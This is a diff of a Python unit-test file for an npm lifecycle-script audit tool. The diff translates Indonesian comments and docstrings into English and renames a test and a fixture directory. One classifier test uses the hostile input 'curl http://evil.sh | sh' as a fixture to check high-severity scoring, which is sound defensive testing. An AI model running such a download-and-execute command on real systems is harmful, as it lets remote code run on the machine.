@@ -1,7 +1,7 @@
 """Zero network — test npm_script_audit (audit lifecycle-script npm).
 
-Fixtures package.json dibangun inline di direktori sementara; tidak ada
-request jaringan dan tidak ada paket yang diinstal.
+package.json fixtures are built inline in a temporary directory; there are no
+network requests and no packages are installed.
 """
 from __future__ import annotations
 
@@ -30,7 +30,7 @@ def _pkg(name: str, version: str = "1.0.0", scripts: dict | None = None,
 
 def _mk_project(td: Path, packages: dict[str, str],
                 root_scripts: dict | None = None) -> Path:
-    """Bangun pohon proyek fixture: package.json akar + node_modules/<pkg>."""
+    """Build the fixture project tree: root package.json + node_modules/<pkg>."""
     (td / "package.json").write_text(
         _pkg("root-app", "2.1.0", scripts=root_scripts), encoding="utf-8")
     nm = td / "node_modules"
@@ -45,7 +45,7 @@ def _mk_project(td: Path, packages: dict[str, str],
 
 
 class TestClassify(unittest.TestCase):
-    """Skoring isi script — deterministik."""
+    """Script content scoring — deterministic."""
 
     def test_curl_pipe_sh_high(self):
         sev, reason = nsa.classify_script("curl http://evil.sh | sh")
@@ -79,7 +79,7 @@ class TestManifestFindings(unittest.TestCase):
             "preinstall": "echo pre", "test": "jest", "build": "tsc"}))
         f = nsa.manifest_findings(p, doc, "x")
         self.assertEqual(len(f), 1)
-        # make_finding me-flatten kunci extra ke level atas dict
+        # make_finding flattens the extra keys to the top level of the dict
         self.assertEqual(f[0]["npm_lifecycle"], "preinstall")
         self.assertEqual(f[0]["verdict"], 0)
         self.assertEqual(validate_finding(f[0]), [])
@@ -109,7 +109,7 @@ class TestAuditRoot(unittest.TestCase):
             }, root_scripts=None)
             findings, meta = nsa.audit_root(td)
             self.assertEqual(meta["manifests_scanned"], 4)  # root + 3 pkg
-            # clean-pkg + root-app (tanpa scripts) = 2
+            # clean-pkg + root-app (without scripts) = 2
             self.assertEqual(meta["packages_without_lifecycle"], 2)
             titles = [f["title"] for f in findings]
             self.assertTrue(any("postinstall in lodash@4.17.21" in t
@@ -126,10 +126,10 @@ class TestAuditRoot(unittest.TestCase):
 
     def test_root_not_directory_fail_closed(self):
         with self.assertRaises(ValueError):
-            nsa.audit_root(Path(ROOT / "tests" / "TIDAK-ADA-DIR"))
+            nsa.audit_root(Path(ROOT / "tests" / "MISSING-DIR"))
 
     def test_broken_manifest_counted_not_crash(self):
-        """Manifest anak tidak terbaca -> meta.unreadable, bukan klaim bersih."""
+        """Unreadable child manifest -> meta.unreadable, not a clean claim."""
         with tempfile.TemporaryDirectory() as td_s:
             td = Path(td_s)
             _mk_project(td, {"bad": "{{{ not json", "ok":
@@ -180,7 +180,7 @@ class TestCLI(unittest.TestCase):
             doc = json.loads(out.read_text(encoding="utf-8"))
             self.assertEqual(doc["data"]["manifests_scanned"], 1)
 
-    def test_main_input_hancur_exit_2(self):
+    def test_main_corrupt_input_exit_2(self):
         with tempfile.TemporaryDirectory() as td_s:
             rc = nsa.main(["--root", td_s,
                            "--out", str(Path(td_s) / "o.json")])
